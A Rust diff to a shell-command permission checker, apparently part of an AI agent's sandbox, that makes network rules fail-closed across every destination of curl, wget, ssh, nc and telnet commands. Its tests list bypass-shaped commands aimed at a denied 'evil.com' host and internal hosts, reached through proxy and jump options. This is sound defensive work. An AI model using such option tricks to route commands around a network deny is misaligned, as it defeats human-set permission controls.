@@ -241,18 +241,32 @@ impl PermissionModel {
         // Network endpoint rules are the production caller for
         // `RuleFile::matches_network` (contract 042): a command that targets a
         // host with an explicit network rule is decided by that rule before
-        // the heuristic runs.
-        if let Some(endpoint) = network_endpoint(command)
-            && let Some(allow) = self.rules.network_decision(endpoint.0.as_str(), endpoint.1)
-        {
-            return PermissionVerdict {
-                decision: if allow {
-                    Decision::Allow
-                } else {
-                    Decision::Deny
-                },
-                kind: PermissionKind::Network,
-            };
+        // the heuristic runs. FAIL-CLOSED (批2 review F5): EVERY candidate
+        // destination must carry an explicit allow for the rule layer to
+        // allow; one deny — or one unjudged destination among judged ones —
+        // denies (or falls through to the heuristic, which cannot auto-allow
+        // a network command under ask). A single candidate's allow can no
+        // longer route a command around a deny on its other destination.
+        let endpoints = network_endpoints(command);
+        if !endpoints.is_empty() {
+            let decisions: Vec<Option<bool>> = endpoints
+                .iter()
+                .map(|(host, port)| self.rules.network_decision(host, *port))
+                .collect();
+            if decisions.iter().any(|d| d == &Some(false)) {
+                return PermissionVerdict {
+                    decision: Decision::Deny,
+                    kind: PermissionKind::Network,
+                };
+            }
+            if decisions.iter().all(|d| d == &Some(true)) {
+                return PermissionVerdict {
+                    decision: Decision::Allow,
+                    kind: PermissionKind::Network,
+                };
+            }
+            // Mixed judged/unjudged: fall through to the heuristic — an
+            // unjudged destination must not inherit an allow from another.
         }
         match self.classify_segments(command, &segments) {
             Classification::Safe => PermissionVerdict {
@@ -780,23 +794,50 @@ fn git_write_flag(command: &str) -> bool {
     false
 }
 
-/// Extracts a host (and optional port) from a network command's destination
-/// token, for `curl` / `wget` / `ssh` / `nc` / `netcat` / `telnet`. The verb
+/// Extracts every host (and optional port) a network command could target,
+/// for `curl` / `wget` / `ssh` / `nc` / `netcat` / `telnet`. The verb
 /// is recognized at any token position by basename, so an absolute path
 /// (`/usr/bin/curl …`) or an `env curl …` prefix cannot bypass a network rule
-/// (contract 052). Returns `None` when no endpoint is recognizable, so a
-/// command the extractor cannot parse falls through to the heuristic verdict.
+/// (contract 052). Returns every URL- or `@`-shaped candidate plus the last
+/// positional — the caller requires the rules to judge ALL of them, so an
+/// option value cannot seize the single slot and route a deny around
+/// (contract 042 批2修订, third-party review N1 + 批2 review F5: enumerating
+/// option spellings was itself incomplete — `-x proxy`, `-J jump`, `-u`…).
+/// The token following ANY option-like token is consumed as its value
+/// unless the option carries `=`; the last non-option token stays eligible
+/// as the bare-host destination (ssh host).
 #[must_use]
-fn network_endpoint(command: &str) -> Option<(String, Option<u16>)> {
+fn network_endpoints(command: &str) -> Vec<(String, Option<u16>)> {
     let tokens: Vec<&str> = command.split_whitespace().collect();
     let verb_index = tokens.iter().position(|token| {
         let verb = token.rsplit('/').next().unwrap_or(token);
         matches!(verb, "curl" | "wget" | "ssh" | "nc" | "netcat" | "telnet")
-    })?;
-    for token in &tokens[verb_index + 1..] {
-        if token.starts_with('-') {
+    });
+    let Some(verb_index) = verb_index else {
+        return Vec::new();
+    };
+    // The last positional (bare-host destination) index.
+    let last_positional = tokens[verb_index + 1..]
+        .iter()
+        .rposition(|token| !token.starts_with('-'))
+        .map(|offset| verb_index + 1 + offset);
+    // Tokens CONSUMED as option values: the token right after any
+    // option-like token that does not carry its value via `=`.
+    let mut consumed: std::collections::HashSet<usize> = std::collections::HashSet::new();
+    for offset in 0..tokens.len().saturating_sub(verb_index + 1) {
+        let index = verb_index + 1 + offset;
+        let token = tokens[index];
+        if !token.starts_with('-') || token.contains('=') {
             continue;
         }
+        if let Some(next) = tokens.get(index + 1)
+            && !next.starts_with('-')
+        {
+            consumed.insert(index + 1);
+        }
+    }
+    let mut endpoints: Vec<(String, Option<u16>)> = Vec::new();
+    let mut push_endpoint = |token: &str| {
         let token = token
             .trim_start_matches("https://")
             .trim_start_matches("http://");
@@ -811,11 +852,27 @@ fn network_endpoint(command: &str) -> Option<(String, Option<u16>)> {
             Some((h, p)) => (h, p.parse::<u16>().ok()),
             None => (host_and_port, None),
         };
-        if (host.contains('.') || host == "localhost") && !host.is_empty() {
-            return Some((host.to_owned(), port));
+        if (host.contains('.') || host == "localhost")
+            && !host.is_empty()
+            && !endpoints.iter().any(|(held, _)| held == host)
+        {
+            endpoints.push((host.to_owned(), port));
         }
+    };
+    for (offset, token) in tokens[verb_index + 1..].iter().enumerate() {
+        let index = verb_index + 1 + offset;
+        if token.starts_with('-') || consumed.contains(&index) {
+            continue;
+        }
+        let is_url = token.contains("://");
+        let is_user_host = token.contains('@');
+        let is_last_positional = Some(index) == last_positional;
+        if !is_url && !is_user_host && !is_last_positional {
+            continue;
+        }
+        push_endpoint(token);
     }
-    None
+    endpoints
 }
 
 #[cfg(test)]
@@ -1161,6 +1218,121 @@ mod tests {
         assert_eq!(
             model.evaluate("curl https://ok.example.com/x").decision,
             Decision::Ask
+        );
+    }
+
+    #[test]
+    fn test_option_values_cannot_seize_network_endpoint() {
+        // Contract 042 批2修订 (third-party review N1): a dotted option
+        // value (`-o out.html`, `-A evil.com`, `-F file=@photo.jpg`) must
+        // not claim the endpoint slot — the explicit deny on the REAL host
+        // keeps deciding. The three report reproduction shapes plus the
+        // bare-host (ssh) form that must keep working.
+        let rules = RuleFile {
+            network: vec![crate::rules::NetworkRule {
+                allow: false,
+                host: "evil.com".to_owned(),
+                port: None,
+            }],
+            ..RuleFile::default()
+        };
+        let model = PermissionModel::new(ApprovalPolicy::Never, rules);
+        // ApprovalPolicy::Never auto-allows anything the heuristic lets
+        // through — the only way a bypass was observable was the rule NOT
+        // participating. All three must deny.
+        for command in [
+            "curl -o out.html http://evil.com",
+            "curl -F file=@photo.jpg http://evil.com",
+            "curl -A evil.com http://evil.com",
+        ] {
+            assert_eq!(
+                model.evaluate(command).decision,
+                Decision::Deny,
+                "{command:?}: the explicit network deny must decide"
+            );
+        }
+        // The mis-attribution face: a rule for the option value's host must
+        // NOT fire for a command whose real destination differs.
+        let rules2 = RuleFile {
+            network: vec![crate::rules::NetworkRule {
+                allow: false,
+                host: "out.html".to_owned(),
+                port: None,
+            }],
+            ..RuleFile::default()
+        };
+        let model2 = PermissionModel::new(ApprovalPolicy::Never, rules2);
+        assert_ne!(
+            model2.evaluate("curl -o out.html http://ok.com").decision,
+            Decision::Deny,
+            "the option value must not be judged as the endpoint"
+        );
+        // The bare-host destination (ssh host form) still resolves.
+        let rules3 = RuleFile {
+            network: vec![crate::rules::NetworkRule {
+                allow: false,
+                host: "jump.example.com".to_owned(),
+                port: None,
+            }],
+            ..RuleFile::default()
+        };
+        let model3 = PermissionModel::new(ApprovalPolicy::Never, rules3);
+        assert_eq!(
+            model3.evaluate("ssh jump.example.com").decision,
+            Decision::Deny,
+            "the last positional bare host keeps resolving"
+        );
+    }
+
+    #[test]
+    fn test_option_values_cannot_route_around_deny_multi_candidate() {
+        // 批2 review F5: the value-skip list is complete by CONSTRUCTION —
+        // the token after any option is consumed — and the rule layer judges
+        // EVERY candidate: one deny denies; one allow among unjudged
+        // destinations does not blanket-allow.
+        let deny_internal = RuleFile {
+            network: vec![crate::rules::NetworkRule {
+                allow: false,
+                host: "db.internal".to_owned(),
+                port: None,
+            }],
+            ..RuleFile::default()
+        };
+        let model = PermissionModel::new(ApprovalPolicy::Never, deny_internal);
+        // Proxy option value before the real destination: the deny decides.
+        assert_eq!(
+            model
+                .evaluate("curl -x http://proxy.internal:8080 https://db.internal")
+                .decision,
+            Decision::Deny,
+            "the proxy option value cannot seize the slot"
+        );
+        // ssh ProxyJump: the jump host is user@-shaped; the deny on the
+        // destination still decides.
+        assert_eq!(
+            model
+                .evaluate("ssh -J user@bastion.internal db.internal")
+                .decision,
+            Decision::Deny,
+            "the jump host cannot route the deny around"
+        );
+        // Fail-closed allow: a rule allow on ONE destination must not
+        // blanket-allow a command with an unjudged other destination.
+        let allow_one = RuleFile {
+            network: vec![crate::rules::NetworkRule {
+                allow: true,
+                host: "ok.example.com".to_owned(),
+                port: None,
+            }],
+            ..RuleFile::default()
+        };
+        let model2 = PermissionModel::new(ApprovalPolicy::Ask, allow_one);
+        assert_eq!(
+            model2
+                .evaluate("curl https://ok.example.com https://other.example.com")
+                .decision,
+            Decision::Ask,
+            "one judged-allow does not cover the unjudged second destination —              the mixed case falls to the heuristic (ask), never a blanket allow"
         );
     }
 
